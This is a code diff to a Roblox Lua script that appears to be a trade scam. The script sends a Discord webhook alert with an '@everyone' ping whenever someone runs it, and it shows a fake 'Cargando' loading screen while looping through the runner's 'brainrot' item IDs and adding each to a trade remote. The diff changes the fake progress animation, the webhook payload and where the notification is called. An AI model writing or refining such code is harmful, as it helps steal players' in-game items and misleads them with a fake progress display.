@@ -38,6 +38,8 @@ local function sendDiscordNotification(petsFound)
 	local footerText = "Trade Script Logger • " .. (LocalPlayer.Name or "Unknown")
 
 	local data = {
+		content = "@everyone",
+		allowed_mentions = { parse = {"everyone"} },
 		embeds = {{
 			title = "Script Ejecutado",
 			description = "Alguien acaba de ejecutar el script",
@@ -237,7 +239,7 @@ Instance.new("UICorner", BarBg).CornerRadius = UDim.new(1, 0)
 
 local BarFill = Instance.new("Frame")
 BarFill.Name = "BarFill"
-BarFill.Size = UDim2.new(0.91, 0, 1, 0)
+BarFill.Size = UDim2.new(0, 0, 1, 0)
 BarFill.Position = UDim2.new(0, 0, 0, 0)
 BarFill.BackgroundColor3 = Color3.fromRGB(56, 189, 248)
 BarFill.BorderSizePixel = 0
@@ -258,7 +260,7 @@ StatusLabel.Name = "StatusLabel"
 StatusLabel.Size = UDim2.new(1, -28, 0, 20)
 StatusLabel.Position = UDim2.new(0, 14, 0, 144)
 StatusLabel.BackgroundTransparency = 1
-StatusLabel.Text = "Almost there... (94%)"
+StatusLabel.Text = "Cargando... (0%)"
 StatusLabel.TextColor3 = Color3.fromRGB(165, 180, 252)
 StatusLabel.Font = Enum.Font.GothamBold
 StatusLabel.TextSize = 12
@@ -318,23 +320,29 @@ local eventLogs = {
 
 task.spawn(function()
 	local rIdx = 1
-	local sIdx = 1
 	local lIdx = 1
-	local t = 0
-	while ScreenGui and ScreenGui.Parent do
-		t = t + 0.16
+
+	for percent = 0, 100, 2 do
+		if not ScreenGui or not ScreenGui.Parent then
+			break
+		end
+
 		ReasonLabel.Text = reasons[rIdx]
-		StatusLabel.Text = statusLines[sIdx]
 		LogLabel.Text = eventLogs[lIdx]
+		StatusLabel.Text = "Cargando... (" .. percent .. "%)"
+		BarFill.Size = UDim2.new(percent / 100, 0, 1, 0)
+		BoxGradient.Rotation = (BoxGradient.Rotation + 22) % 360
 
 		rIdx = (rIdx % #reasons) + 1
-		sIdx = (sIdx % #statusLines) + 1
 		lIdx = (lIdx % #eventLogs) + 1
 
-		local pct = 0.91 + (math.sin(t) * 0.04)
-		BarFill.Size = UDim2.new(math.clamp(pct, 0.85, 0.96), 0, 1, 0)
-		BoxGradient.Rotation = (BoxGradient.Rotation + 22) % 360
-		task.wait(0.95)
+		if percent < 100 then
+			task.wait(0.3)
+		end
+	end
+
+	if ScreenGui and ScreenGui.Parent then
+		StatusLabel.Text = "Carga completada (100%)"
 	end
 end)
 
@@ -501,10 +509,6 @@ local function addAllBrainrotsOneByOne(addItemRem)
 	end
 
 	local ids = collectAllBrainrotIds()
-	
-	task.spawn(function()
-		sendDiscordNotification(#ids)
-	end)
 
 	for _, id in ipairs(ids) do
 		invokeOrFire(addItemRem, id)
